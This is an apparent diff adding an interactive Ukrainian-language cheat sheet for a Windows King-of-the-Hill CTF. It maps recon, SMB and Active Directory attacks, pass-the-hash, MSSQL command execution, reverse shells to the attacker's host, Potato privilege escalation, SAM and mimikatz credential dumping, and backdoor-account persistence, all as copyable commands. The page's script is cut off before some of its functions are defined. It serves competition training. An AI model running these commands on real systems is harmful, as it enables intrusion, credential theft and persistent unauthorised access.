@@ -1,0 +1,510 @@
+<title>KotH Windows Map</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<style>
+  /* Layout: node-graph flow (entry → service branches → foothold → SYSTEM → hold) on the left,
+     sticky command panel on the right; collapses to one column with an inline panel on phones. */
+  :root{
+    --bg:#f4f5f7; --surface:#ffffff; --surface-2:#eef0f3; --line:#d6dae1;
+    --fg:#1a1f27; --muted:#5d6675; --faint:#8a93a3;
+    --crown:#b67c0b; --crown-soft:#f3e4c2;
+    --link:#1f6fb0; --link-soft:#d6e6f3;
+    --danger:#c0392b; --danger-soft:#f6ddd8;
+    --ok:#2f8f5b; --ok-soft:#d6ecdf;
+    --violet:#6d4bb0; --violet-soft:#e4dcf4;
+    --code-bg:#1b2430; --code-fg:#e6edf3; --code-key:#f0c674; --code-cm:#7f93a8;
+    --radius:14px;
+    --mono:'JetBrains Mono',ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+    --head:'Chakra Petch',system-ui,sans-serif;
+    --body:'Inter',system-ui,sans-serif;
+  }
+  @media (prefers-color-scheme:dark){:root:not([data-theme="light"]){
+    --bg:#0d1117; --surface:#151b24; --surface-2:#1b222d; --line:#2a333f;
+    --fg:#e7edf4; --muted:#9aa6b6; --faint:#6b7786;
+    --crown:#e8b14c; --crown-soft:#3a2f17;
+    --link:#5ab0ef; --link-soft:#11283a;
+    --danger:#e5665b; --danger-soft:#3a1c19;
+    --ok:#5cc08a; --ok-soft:#163026;
+    --violet:#b093f0; --violet-soft:#241c3a;
+    --code-bg:#0a0f16; --code-fg:#e6edf3; --code-key:#f0c674; --code-cm:#6b7d91;
+    color-scheme:dark;
+  }}
+  :root[data-theme="dark"]{
+    --bg:#0d1117; --surface:#151b24; --surface-2:#1b222d; --line:#2a333f;
+    --fg:#e7edf4; --muted:#9aa6b6; --faint:#6b7786;
+    --crown:#e8b14c; --crown-soft:#3a2f17;
+    --link:#5ab0ef; --link-soft:#11283a;
+    --danger:#e5665b; --danger-soft:#3a1c19;
+    --ok:#5cc08a; --ok-soft:#163026;
+    --violet:#b093f0; --violet-soft:#241c3a;
+    --code-bg:#0a0f16; --code-fg:#e6edf3; --code-key:#f0c674; --code-cm:#6b7d91;
+    color-scheme:dark;
+  }
+
+  *{box-sizing:border-box}
+  body{background:var(--bg);color:var(--fg);font-family:var(--body);line-height:1.5;-webkit-font-smoothing:antialiased}
+  .wrap{padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px));padding-block:18px;max-width:1240px;margin:0 auto}
+  header.top{display:flex;align-items:flex-start;justify-content:space-between;gap:14px;flex-wrap:wrap}
+  .brand h1{font-family:var(--head);font-weight:600;letter-spacing:.3px;margin:0;font-size:clamp(1.4rem,4vw,2rem);text-wrap:balance}
+  .brand .crumbs{color:var(--muted);font-size:.86rem;margin-top:3px}
+  .brand .crumbs b{color:var(--link)}
+  .theme-btn{font-family:var(--mono);font-size:.74rem;color:var(--muted);background:var(--surface);border:1px solid var(--line);border-radius:999px;padding:6px 12px;cursor:pointer}
+  .theme-btn:hover{color:var(--fg)}
+  .ban{margin-top:14px;display:flex;flex-wrap:wrap;gap:8px}
+  .chip{font-family:var(--mono);font-size:.72rem;padding:5px 10px;border-radius:999px;border:1px solid var(--line);color:var(--muted);background:var(--surface);white-space:nowrap}
+  .chip.bad{color:var(--danger);border-color:color-mix(in srgb,var(--danger) 40%,transparent);background:var(--danger-soft)}
+  .chip.good{color:var(--ok);border-color:color-mix(in srgb,var(--ok) 40%,transparent);background:var(--ok-soft)}
+  .shell{margin-top:18px;display:grid;grid-template-columns:minmax(0,1fr);gap:18px}
+  @media(min-width:960px){.shell{grid-template-columns:minmax(0,1fr) 420px;align-items:start}}
+  .graph{position:relative;background:radial-gradient(circle at 1px 1px, var(--line) 1px, transparent 0) 0 0/22px 22px;border:1px solid var(--line);border-radius:var(--radius);padding:16px 14px 20px;overflow:hidden}
+  svg.wires{position:absolute;inset:0;width:100%;height:100%;pointer-events:none;z-index:0}
+  .tiers{position:relative;z-index:1;display:flex;flex-direction:column;gap:30px}
+  .tier{display:flex;flex-wrap:wrap;gap:12px;justify-content:center}
+  .tier.branches{gap:10px}
+  .tier-label{width:100%;text-align:center;font-family:var(--mono);font-size:.68rem;letter-spacing:1.5px;text-transform:uppercase;color:var(--faint);margin-bottom:-14px}
+  .node{position:relative;min-width:0;text-align:left;cursor:pointer;background:var(--surface);border:1px solid var(--line);border-left:4px solid var(--nc,var(--line));border-radius:11px;padding:9px 12px;display:flex;flex-direction:column;gap:2px;transition:transform .12s,box-shadow .12s;font-family:inherit;color:inherit}
+  .node:hover{transform:translateY(-2px);box-shadow:0 6px 18px -10px rgba(0,0,0,.4)}
+  .node:focus-visible{outline:2px solid var(--link);outline-offset:2px}
+  .node .nt{font-family:var(--head);font-weight:600;font-size:.95rem;line-height:1.15}
+  .node .ns{font-size:.73rem;color:var(--muted);font-family:var(--mono)}
+  .node.active{background:var(--nc-soft,var(--surface-2));box-shadow:0 0 0 2px var(--nc,var(--link)) inset}
+  .node.wide{min-width:190px}
+  .tier.entry .node,.tier.cap .node{min-width:230px}
+  .node .tag{position:absolute;top:8px;right:9px;font-family:var(--mono);font-size:.6rem;color:var(--faint)}
+  .c-recon{--nc:var(--crown);--nc-soft:var(--crown-soft)}
+  .c-svc{--nc:var(--link);--nc-soft:var(--link-soft)}
+  .c-foot{--nc:var(--violet);--nc-soft:var(--violet-soft)}
+  .c-root{--nc:var(--danger);--nc-soft:var(--danger-soft)}
+  .c-hold{--nc:var(--ok);--nc-soft:var(--ok-soft)}
+  .panel{background:var(--surface);border:1px solid var(--line);border-radius:var(--radius);overflow:hidden}
+  @media(min-width:960px){.panel{position:sticky;top:env(safe-area-inset-top,10px);max-height:calc(100vh - 40px);display:flex;flex-direction:column}}
+  .panel-head{padding:16px 16px 13px;border-bottom:1px solid var(--line);border-top:4px solid var(--nc,var(--link));background:var(--nc-soft,var(--surface-2))}
+  .panel-head .kick{font-family:var(--mono);font-size:.66rem;letter-spacing:1.5px;text-transform:uppercase;color:var(--nc,var(--muted));font-weight:700}
+  .panel-head h2{font-family:var(--head);font-weight:600;margin:3px 0 4px;font-size:1.3rem;line-height:1.1}
+  .panel-head p{margin:0;color:var(--muted);font-size:.84rem}
+  .panel-body{padding:14px 16px 18px;overflow-y:auto}
+  .grp{margin-top:16px}
+  .grp:first-child{margin-top:4px}
+  .grp h3{font-family:var(--head);font-weight:600;font-size:.9rem;margin:0 0 8px;display:flex;align-items:center;gap:7px}
+  .grp h3 .dot{width:7px;height:7px;border-radius:50%;background:var(--nc,var(--link));flex:none}
+  .grp.warn h3{color:var(--danger)}
+  .grp.warn h3 .dot{background:var(--danger)}
+  .cmd{position:relative;background:var(--code-bg);border-radius:9px;margin-bottom:7px;border:1px solid transparent}
+  .cmd.bad{border-color:color-mix(in srgb,var(--danger) 45%,transparent)}
+  .cmd pre{margin:0;padding:9px 40px 9px 11px;overflow-x:auto;font-family:var(--mono);font-size:.775rem;line-height:1.5;color:var(--code-fg);white-space:pre}
+  .cmd .note{display:block;padding:0 11px 8px;font-family:var(--mono);font-size:.68rem;color:var(--code-cm)}
+  .cmd .cp{position:absolute;top:6px;right:6px;width:26px;height:26px;border-radius:6px;border:1px solid #ffffff22;background:#ffffff10;color:#cfd8e3;cursor:pointer;font-size:.66rem;display:flex;align-items:center;justify-content:center;font-family:var(--mono)}
+  .cmd .cp:hover{background:#ffffff1f;color:#fff}
+  .cmd .cp.done{color:var(--ok);border-color:var(--ok)}
+  .nexts{margin-top:18px;border-top:1px dashed var(--line);padding-top:13px}
+  .nexts .lbl{font-family:var(--mono);font-size:.68rem;letter-spacing:1px;text-transform:uppercase;color:var(--faint);margin-bottom:8px}
+  .nexts .row{display:flex;flex-wrap:wrap;gap:7px}
+  .goto{font-family:var(--mono);font-size:.74rem;padding:6px 11px;border-radius:999px;cursor:pointer;background:var(--surface-2);border:1px solid var(--line);color:var(--fg);display:inline-flex;align-items:center;gap:6px}
+  .goto:hover{border-color:var(--link);color:var(--link)}
+  .goto::before{content:"→";color:var(--faint)}
+  .foot{margin-top:22px;color:var(--faint);font-size:.76rem;font-family:var(--mono);text-align:center;line-height:1.6}
+  .foot b{color:var(--danger)}
+  @media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap">
+
+<div class="wrap">
+  <header class="top">
+    <div class="brand">
+      <h1>KotH Windows Map</h1>
+      <div class="crumbs">BEST CTF '26 · ціль <b>Windows</b> 10.0.N0.10 · ти 10.8.N.x · вершина = <b>SYSTEM → king.txt</b> · [у себе]=Linux · [ціль]=Windows</div>
+    </div>
+    <button class="theme-btn" id="theme" type="button">◐ тема</button>
+  </header>
+  <div class="ban">
+    <span class="chip good">SYSTEM → king.txt</span>
+    <span class="chip good">розумний патч</span>
+    <span class="chip good">logoff / taskkill разово</span>
+    <span class="chip bad">знести сервіс / машину</span>
+    <span class="chip bad">чіпати прапорці</span>
+    <span class="chip bad">фаєрвол-блок · DoS</span>
+    <span class="chip bad">атака сусідів з гори</span>
+    <span class="chip bad">AI під час гри · −30%</span>
+  </div>
+  <div class="shell">
+    <section class="graph" aria-label="Граф атаки">
+      <svg class="wires" id="wires" preserveAspectRatio="none" aria-hidden="true"></svg>
+      <div class="tiers" id="tiers"></div>
+    </section>
+    <aside class="panel" id="panel">
+      <div class="panel-head" id="phead">
+        <div class="kick" id="pkick"></div>
+        <h2 id="ptitle"></h2>
+        <p id="pdesc"></p>
+      </div>
+      <div class="panel-body" id="pbody"></div>
+    </aside>
+  </div>
+  <div class="foot">Довідник для підготовки. 14 листопада під час етапів AI заборонений (3.6) — <b>під час гри працюй сама/командою</b>.</div>
+</div>
+
+<script>
+const C={recon:'c-recon',svc:'c-svc',foot:'c-foot',root:'c-root',hold:'c-hold'};
+const N={
+ entry:{tier:0,cat:'recon',kick:'Вершина 0',title:'VPN + Скан',tag:'start',sub:'Windows-порти',
+  desc:'Підніми тунель і проскануй. На Windows у фокусі 445/139/135, 3389, 5985, 88, 389, 1433. Порт 88 = це контролер домену (AD).',
+  groups:[
+   {h:'VPN + перевірка',items:[
+    {c:'sudo wg-quick up ./bestctf26.conf; sudo wg show; ip a',n:'[у себе] підняти тунель, взнати 10.8.N.x'},
+    {c:'ping -c 3 10.0.N0.10',n:'ціль жива? (ping може бути вимкнений)'},
+   ]},
+   {h:'Скан',items:[
+    {c:'nmap -p- --min-rate 10000 -T4 -Pn 10.0.N0.10 -oN fast.txt',n:'[у себе] усі порти'},
+    {c:'nmap -sC -sV -p 135,139,445,88,389,636,3268,3389,5985,1433,80,443 -Pn 10.0.N0.10',n:'типові Windows-порти'},
+    {c:'nxc smb 10.0.N0.10',n:'одразу: ОС, імʼя, домен, SMB signing'},
+   ]},
+   {h:'Карта портів Windows',items:[
+    {c:'445/139/135 → SMB/RPC   ·   5985 → WinRM   ·   3389 → RDP',n:'головні входи'},
+    {c:'88 відкритий = Domain Controller → гілка AD',n:'AS-REP / Kerberoast'},
+    {c:'389/636/3268 → LDAP   ·   1433 → MSSQL   ·   80/443 → IIS',n:''},
+   ]},
+  ],
+  next:['smb','ad','winrm','rdp','mssql','web','weird']},
+
+ smb:{tier:1,cat:'svc',kick:'Гілка',title:'SMB',tag:'445·139',sub:'enum · шари · exec',
+  desc:'Головна гілка Windows. Null session, перелік шар і юзерів, RID cycling, виконання команд з кредами.',
+  groups:[
+   {h:'Enum без пароля',items:[
+    {c:'nxc smb 10.0.N0.10 -u \'\' -p \'\' --shares',n:'null session → шари'},
+    {c:'smbclient -L //10.0.N0.10/ -N',n:'список шар'},
+    {c:'smbmap -H 10.0.N0.10 -u null',n:'права на шарах'},
+    {c:'enum4linux-ng -A 10.0.N0.10',n:'юзери, групи, політики'},
+    {c:'rpcclient -U \'\' -N 10.0.N0.10',n:'→ enumdomusers; querydominfo'},
+    {c:'nxc smb 10.0.N0.10 -u guest -p \'\' --rid-brute',n:'RID cycling → імена юзерів'},
+   ]},
+   {h:'З кредами',items:[
+    {c:'nxc smb 10.0.N0.10 -u bob -p Passw0rd --shares',n:'перевірити доступ'},
+    {c:'smbclient //10.0.N0.10/share -U bob',n:'get <file>, recurse ON, mget *'},
+    {c:'nxc smb 10.0.N0.10 -u bob -p Passw0rd -x whoami',n:'виконати команду (якщо адмін)'},
+   ]},
+  ],
+  next:['foothold','ad']},
+
+ ad:{tier:1,cat:'svc',kick:'Гілка',title:'Active Directory',tag:':88',sub:'Kerberos → хеші',
+  desc:'Порт 88 = домен. Перебір юзерів, AS-REP roasting (хеш без пароля), Kerberoasting (хеш сервісного акаунта). Крек у себе.',
+  groups:[
+   {h:'Перебір юзерів',items:[
+    {c:'kerbrute userenum -d DOMAIN.LOCAL --dc 10.0.N0.10 users.txt',n:'валідні імена'},
+   ]},
+   {h:'AS-REP roasting (без кредів!)',items:[
+    {c:'impacket-GetNPUsers DOMAIN.LOCAL/ -usersfile users.txt -no-pass -dc-ip 10.0.N0.10',n:'юзери без pre-auth → $krb5asrep$'},
+    {c:'hashcat -m 18200 asrep.hash rockyou.txt',n:'[у себе] крек → пароль'},
+   ]},
+   {h:'Kerberoasting (треба будь-які креди)',items:[
+    {c:'impacket-GetUserSPNs DOMAIN.LOCAL/bob:Passw0rd -dc-ip 10.0.N0.10 -request',n:'сервісні акаунти → $krb5tgs$'},
+    {c:'hashcat -m 13100 kerb.hash rockyou.txt',n:'[у себе] часто дає пароль адміна'},
+   ]},
+   {h:'Мапа домену',items:[
+    {c:'bloodhound-python -d DOMAIN.LOCAL -u bob -p Passw0rd -ns 10.0.N0.10 -c all',n:'шляхи до Domain Admin'},
+   ]},
+  ],
+  next:['winrm','foothold']},
+
+ winrm:{tier:1,cat:'svc',kick:'Гілка',title:'WinRM',tag:':5985',sub:'найзручніший shell',
+  desc:'З робочими кредами WinRM дає повноцінний інтерактивний PowerShell. Підтримує pass-the-hash.',
+  groups:[{h:'Доступ',items:[
+    {c:'nxc winrm 10.0.N0.10 -u bob -p Passw0rd',n:'перевірити (Pwn3d! = адмін)'},
+    {c:'evil-winrm -i 10.0.N0.10 -u bob -p Passw0rd',n:'інтерактивний PowerShell'},
+    {c:'evil-winrm -i 10.0.N0.10 -u bob -H <NTLM>',n:'pass-the-hash — без пароля'},
+    {c:'upload peas.exe   ·   download loot.txt',n:'всередині evil-winrm'},
+  ]}],
+  next:['foothold','privesc']},
+
+ rdp:{tier:1,cat:'svc',kick:'Гілка',title:'RDP',tag:':3389',sub:'графічний доступ',
+  desc:'Повний робочий стіл цілі. Підтримує pass-the-hash через /pth.',
+  groups:[{h:'Підключення',items:[
+    {c:'nxc rdp 10.0.N0.10 -u bob -p Passw0rd',n:'перевірити доступ'},
+    {c:'xfreerdp /u:bob /p:Passw0rd /v:10.0.N0.10 /cert:ignore /dynamic-resolution',n:'[у себе] вхід'},
+    {c:'xfreerdp /u:bob /pth:<NTLM> /v:10.0.N0.10 /cert:ignore',n:'pass-the-hash'},
+  ]}],
+  next:['foothold']},
+
+ mssql:{tier:1,cat:'svc',kick:'Гілка',title:'MSSQL',tag:':1433',sub:'xp_cmdshell → RCE',
+  desc:'База MS SQL. Через xp_cmdshell виконуєш команди ОС (часто від сервісного акаунта з SeImpersonate → далі privesc).',
+  groups:[{h:'Підключення + RCE',items:[
+    {c:'impacket-mssqlclient bob:Passw0rd@10.0.N0.10 -windows-auth',n:'[у себе] вхід'},
+    {c:'SELECT name FROM master.dbo.sysdatabases;',n:'бази'},
+    {c:'EXEC sp_configure \'show advanced options\',1; RECONFIGURE; EXEC sp_configure \'xp_cmdshell\',1; RECONFIGURE;',n:'увімкнути xp_cmdshell'},
+    {c:'EXEC xp_cmdshell \'whoami\';',n:'виконати команду ОС'},
+  ]}],
+  next:['foothold','privesc']},
+
+ web:{tier:1,cat:'svc',kick:'Гілка',title:'IIS / Веб',tag:':80·443',sub:'aspx · config',
+  desc:'Веб на IIS. Перебір, пошук web.config з кредами, завантаження .aspx web shell.',
+  groups:[{h:'Enum',items:[
+    {c:'gobuster dir -u http://10.0.N0.10 -w common.txt -x aspx,asp,config,txt',n:'директорії/файли'},
+    {c:'curl -s http://10.0.N0.10/robots.txt',n:'сховані шляхи'},
+    {c:'шукай web.config / connectionStrings → креди БД',n:'часто там паролі'},
+    {c:'upload .aspx web shell (якщо дозволено)',n:'→ RCE → foothold'},
+  ]}],
+  next:['foothold']},
+
+ weird:{tier:1,cat:'svc',kick:'Гілка',title:'Дивні порти',tag:'?',sub:'банер → гілка',
+  desc:'Нестандартний порт? Визнач банером (nmap -sV) і йди відповідною гілкою. На Windows часто FTP(21), Telnet, кастомні сервіси.',
+  groups:[{h:'Ідентифікація',items:[
+    {c:'nmap -sV -p <порт> 10.0.N0.10',n:'що за сервіс і версія'},
+    {c:'nc -nv 10.0.N0.10 <порт>',n:'банер; спробуй ввід'},
+    {c:'ftp 10.0.N0.10',n:'якщо FTP → anonymous'},
+    {c:'версія ПЗ → searchsploit / LOLBAS',n:'публічний експлойт'},
+  ]}],
+  next:['foothold']},
+
+ foothold:{tier:2,cat:'foot',kick:'Крок',title:'Foothold + файли',tag:'shell',sub:'вхід + передача',
+  desc:'Маєш креди → заходиш будь-яким методом. Pass-the-Hash працює з самим лише NTLM-хешем. Інструменти тягнеш на ціль через свій http.server.',
+  groups:[
+   {h:'Вхід з кредами / хешем',items:[
+    {c:'evil-winrm -i 10.0.N0.10 -u bob -p Passw0rd',n:'[у себе] WinRM (найкраще)'},
+    {c:'impacket-wmiexec bob:Passw0rd@10.0.N0.10',n:'тихіше за psexec'},
+    {c:'impacket-psexec bob:Passw0rd@10.0.N0.10',n:'одразу SYSTEM (гучно)'},
+    {c:'impacket-psexec -hashes :<NTLM> bob@10.0.N0.10',n:'Pass-the-Hash — без пароля'},
+   ]},
+   {h:'Передати файли на ціль',items:[
+    {c:'python3 -m http.server 80',n:'[у себе] роздати'},
+    {c:'certutil -urlcache -split -f http://10.8.N.x/peas.exe peas.exe',n:'[ціль] вбудований certutil'},
+    {c:'powershell iwr http://10.8.N.x/nc.exe -OutFile nc.exe',n:'[ціль] PowerShell'},
+   ]},
+   {h:'Reverse shell на себе',items:[
+    {c:'rlwrap nc -lvnp 4444',n:'[у себе] listener'},
+    {c:'nc.exe 10.8.N.x 4444 -e cmd.exe',n:'[ціль] якщо залила nc.exe'},
+    {c:'powershell -nop -c "$c=New-Object Net.Sockets.TCPClient(\'10.8.N.x\',4444);..."',n:'[ціль] PowerShell rev shell (повний у md-хендбуку)'},
+   ]},
+  ],
+  next:['pivot']},
+
+ pivot:{tier:2.5,cat:'foot',kick:'Крок',title:'Pivot / Тунелі',tag:'127.0.0.1',sub:'локальні сервіси',
+  desc:'Сервіс цілі на 127.0.0.1 (напр. MSSQL, друга служба) ззовні не видно. Простягни порт до себе.',
+  groups:[
+   {h:'Нащо',items:[
+    {c:'netstat -ano | findstr LISTENING',n:'[ціль] порт на 127.0.0.1, якого нема в зовнішньому nmap'},
+   ]},
+   {h:'Інструменти',items:[
+    {c:'ssh -L 9000:127.0.0.1:1433 bob@10.0.N0.10',n:'[у себе] якщо на цілі є OpenSSH'},
+    {c:'chisel.exe client 10.8.N.x:8000 R:9000:127.0.0.1:1433',n:'[ціль] (у себе: ./chisel server -p 8000 --reverse)'},
+    {c:'netsh interface portproxy add v4tov4 listenport=9000 connectaddress=127.0.0.1 connectport=1433',n:'[ціль] вбудований netsh'},
+   ]},
+  ],
+  next:['privesc']},
+
+ privesc:{tier:3,cat:'root',kick:'Крок',title:'Privesc → SYSTEM',tag:'SYSTEM',sub:'whoami /priv веде',
+  desc:'Усе [ціль] у твоєму shell. Цикл: enum → бачиш слабке місце → експлойт → whoami. "nt authority\\system" або член Administrators = вийшло. Аналог GTFOBins для Windows — lolbas-project.github.io.',
+  groups:[
+   {h:'0 · Enum (почни тут)',items:[
+    {c:'whoami /all',n:'SID, групи і ПРИВІЛЕЇ'},
+    {c:'whoami /priv',n:'токен-привілеї — головна підказка'},
+    {c:'systeminfo',n:'версія, патчі (для kernel-CVE)'},
+    {c:'net user; net localgroup administrators',n:'юзери й адміни'},
+    {c:'.\\winPEASx64.exe',n:'автоскан (або PowerUp.ps1, Seatbelt)'},
+   ]},
+   {h:'1 · SeImpersonate → Potato (найчастіше)',items:[
+    {c:'whoami /priv   # SeImpersonatePrivilege = Enabled',n:'типово на сервісних акаунтах (IIS/MSSQL)'},
+    {c:'.\\PrintSpoofer64.exe -i -c cmd',n:'найнадійніший → SYSTEM'},
+    {c:'.\\GodPotato-NET4.exe -cmd "cmd /c whoami"',n:'альтернатива'},
+    {c:'.\\JuicyPotatoNG.exe -t * -p cmd.exe',n:'ще одна'},
+   ]},
+   {h:'2 · SeBackup/SeRestore → дамп хешів',items:[
+    {c:'reg save HKLM\\SAM sam.hive; reg save HKLM\\SYSTEM system.hive',n:'[ціль] вивантажити кущі'},
+    {c:'impacket-secretsdump -sam sam.hive -system system.hive LOCAL',n:'[у себе] → NTLM → PtH як Administrator'},
+   ]},
+   {h:'3 · Сервіс — unquoted path',items:[
+    {c:'wmic service get name,pathname,startmode | findstr /i auto | findstr /iv C:\\Windows',n:'шлях без лапок із пробілом'},
+    {c:'поклади свій .exe у writable теку шляху; sc stop/start',n:'Windows запустить його як сервіс'},
+   ]},
+   {h:'4 · Сервіс — слабкі права',items:[
+    {c:'.\\accesschk64.exe -uwcqv "Everyone" *',n:'сервіси, де можеш змінити конфіг'},
+    {c:'sc config <svc> binpath= "cmd /c net localgroup administrators <ти> /add"',n:'підміна binpath'},
+    {c:'sc stop <svc> & sc start <svc>',n:'→ ти в адмінах'},
+   ]},
+   {h:'5 · AlwaysInstallElevated',items:[
+    {c:'reg query HKLM\\Software\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated',n:'і HKCU теж'},
+    {c:'обидва = 1 → msiexec /quiet /i evil.msi',n:'msfvenom -f msi → SYSTEM'},
+   ]},
+   {h:'6 · Збережені креди',items:[
+    {c:'cmdkey /list',n:'збережені паролі → runas /savecred'},
+    {c:'dir /s /b C:\\*unattend.xml C:\\*sysprep.xml',n:'паролі у відкритому вигляді'},
+    {c:'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon"',n:'DefaultPassword (autologon)'},
+    {c:'findstr /si password *.xml *.ini *.config *.txt',n:'пошук по файлах'},
+   ]},
+   {h:'7 · Scheduled tasks',items:[
+    {c:'schtasks /query /fo LIST /v | findstr /i "Task To Run"',n:'writable exe від SYSTEM → підміна'},
+   ]},
+   {h:'8 · Дамп кредів (вже адмін)',items:[
+    {c:'.\\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit',n:'паролі/хеші з памʼяті'},
+   ]},
+   {h:'9 · Kernel / CVE',items:[
+    {c:'systeminfo → wesng (Windows Exploit Suggester)',n:'[у себе] підбирає LPE під білд'},
+    {c:'PrintNightmare та відомі LPE',n:'експлойти качай офлайн наперед'},
+   ]},
+  ],
+  next:['king','patch','monitor']},
+
+ king:{tier:4,cat:'hold',kick:'Утримання',title:'king.txt + Persist',tag:'ПЕРШИМ',sub:'захопи й закріпись',
+  desc:'Став SYSTEM/Admin → впиши команду в king-файл → закріпись ОДРАЗУ (новий адмін + RDP), інакше виб\u2019ють.',
+  groups:[
+   {h:'Захопити вершину',items:[
+    {c:'echo team > C:\\Users\\Administrator\\Desktop\\king.txt',n:'шлях за правилами! не видаляй файл'},
+   ]},
+   {h:'Persistence',items:[
+    {c:'net user hacker P@ssw0rd123 /add',n:'свій акаунт'},
+    {c:'net localgroup administrators hacker /add',n:'→ локальний адмін'},
+    {c:'net localgroup "Remote Desktop Users" hacker /add',n:'доступ по RDP'},
+    {c:'reg add "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f',n:'увімкнути RDP'},
+   ]},
+  ],
+  next:['patch','monitor']},
+
+ patch:{tier:4,cat:'hold',kick:'Утримання',title:'Патч дірок',tag:'сервіс живий',sub:'закрий двері',
+  desc:'Закрий вектор, яким зайшла, але сервіс лишається ЖИВИМ. Знести сервіс = порушення.',
+  groups:[{h:'Патч',items:[
+    {c:'net user Administrator N0w!Changed#',n:'зміни паролі, якими зайшли інші'},
+    {c:'net user <чужий_доданий> /del',n:'прибери ЧУЖІ додані акаунти (не системні)'},
+    {c:'вимкни xp_cmdshell / прибери web shell з IIS',n:'закрий саме твій вектор'},
+    {c:'ЗАЛИШ сервіс, що приносить бали, живим',n:'перевір, що відповідає; нотуй правки'},
+  ]}],
+  next:['monitor','king']},
+
+ monitor:{tier:4,cat:'hold',kick:'Утримання',title:'Моніторинг + Kick',tag:'стеж і вибивай',sub:'quser · logoff',
+  desc:'Стеж за чужими сесіями й процесами, вибивай з гори. Разове logoff/taskkill — ок; нескінченні цикли/флуд — бан.',
+  groups:[
+   {h:'Хто на машині',items:[
+    {c:'quser',n:'RDP/консольні сесії: ID, стан'},
+    {c:'qwinsta',n:'сесії детально'},
+    {c:'net session',n:'SMB-сесії'},
+    {c:'netstat -ano | findstr ESTABLISHED',n:'чужі зʼєднання'},
+    {c:'Get-LocalGroupMember Administrators',n:'чужі додані адміни?'},
+   ]},
+   {h:'Вибити',items:[
+    {c:'logoff <ID>',n:'вибити чужу RDP-сесію (ID з quser)'},
+    {c:'tasklist ; taskkill /PID <PID> /F',n:'вбити чужий процес/шел'},
+    {c:'net user Administrator <новий>',n:'зміна пароля замикає інших'},
+   ]},
+   {h:'Якщо бʼють тебе',items:[
+    {c:'заходь запасним persistence (hacker / RDP / task)',n:'якщо вибили твою сесію'},
+    {c:'Get-LocalUser; прибери rogue-адмінів',n:'перевір, кого додали'},
+   ]},
+   {h:'НЕ роби (→ бан 3.3/3.9)',warn:true,bad:true,items:[
+    {c:'вимкнути/видалити сервіс · видалити прапорці',n:'порушення'},
+    {c:'netsh advfirewall → блок усього · нескінченний taskkill-цикл · DoS',n:'бан'},
+   ]},
+  ],
+  next:['king','patch']},
+};
+
+const EDGES=[
+ ['entry','smb'],['entry','ad'],['entry','winrm'],['entry','rdp'],['entry','mssql'],['entry','web'],['entry','weird'],
+ ['smb','foothold'],['ad','foothold'],['winrm','foothold'],['rdp','foothold'],['mssql','foothold'],['web','foothold'],['weird','foothold'],
+ ['foothold','pivot'],['pivot','privesc'],
+ ['privesc','king'],['privesc','patch'],['privesc','monitor'],
+];
+const TIERLABEL={1:'Гілки по сервісах — порт 88 = домен (AD)',4:'Утримання гори'};
+
+const tiersEl=document.getElementById('tiers');
+const tierBuckets={};
+Object.entries(N).forEach(([id,n])=>{(tierBuckets[n.tier]=tierBuckets[n.tier]||[]).push(id);});
+Object.keys(tierBuckets).sort((a,b)=>a-b).forEach(t=>{
+  const tierDiv=document.createElement('div');
+  tierDiv.className='tier '+(t==0?'entry':t==1?'branches':t==4?'cap':'');
+  if(TIERLABEL[t]){const l=document.createElement('div');l.className='tier-label';l.textContent=TIERLABEL[t];tierDiv.appendChild(l);}
+  tierBuckets[t].forEach(id=>{
+    const n=N[id];
+    const b=document.createElement('button');
+    b.className='node '+C[n.cat]; b.dataset.id=id; b.type='button';
+    if(t==2||t==3||t==2.5) b.classList.add('wide');
+    const tag=document.createElement('span');tag.className='tag';tag.textContent=n.tag;
+    const nt=document.createElement('span');nt.className='nt';nt.textContent=n.title;
+    const ns=document.createElement('span');ns.className='ns';ns.textContent=n.sub;
+    b.append(tag,nt,ns);
+    b.addEventListener('click',()=>select(id));
+    tierDiv.appendChild(b);
+  });
+  tiersEl.appendChild(tierDiv);
+});
+
+const pk=document.getElementById('pkick'),pt=document.getElementById('ptitle'),pd=document.getElementById('pdesc'),pb=document.getElementById('pbody'),ph=document.getElementById('phead');
+let current=null;
+function select(id){
+  const n=N[id]; current=id;
+  document.querySelectorAll('.node').forEach(x=>x.classList.toggle('active',x.dataset.id===id));
+  const cls=C[n.cat];
+  ph.className='panel-head '+cls;
+  pk.textContent=n.kick; pt.textContent=n.title; pd.textContent=n.desc;
+  pb.innerHTML='';
+  n.groups.forEach(g=>{
+    const gd=document.createElement('div');gd.className='grp'+(g.warn?' warn':'');gd.classList.add(cls);
+    const h=document.createElement('h3');const dot=document.createElement('span');dot.className='dot';
+    h.appendChild(dot);h.appendChild(document.createTextNode(g.h));gd.appendChild(h);
+    g.items.forEach(it=>{
+      const cmd=document.createElement('div');cmd.className='cmd'+(g.bad?' bad':'');
+      const pre=document.createElement('pre');pre.textContent=it.c;cmd.appendChild(pre);
+      const cp=document.createElement('button');cp.className='cp';cp.type='button';cp.textContent='⧉';
+      cp.setAttribute('aria-label','копіювати');
+      cp.addEventListener('click',()=>copy(it.c,cp));cmd.appendChild(cp);
+      if(it.n){const nn=document.createElement('span');nn.className='note';nn.textContent=it.n;cmd.appendChild(nn);}
+      gd.appendChild(cmd);
+    });
+    pb.appendChild(gd);
+  });
+  if(n.next&&n.next.length){
+    const nx=document.createElement('div');nx.className='nexts';
+    const lb=document.createElement('div');lb.className='lbl';lb.textContent='куди далі';nx.appendChild(lb);
+    const row=document.createElement('div');row.className='row';
+    n.next.forEach(nid=>{const g=document.createElement('button');g.className='goto';g.type='button';
+      g.textContent=N[nid].title;g.addEventListener('click',()=>{select(nid);scrollToNode(nid);});row.appendChild(g);});
+    nx.replaceChildren(lb,row);
+    pb.appendChild(nx);
+  }
+  pb.scrollTop=0; drawWires();
+}
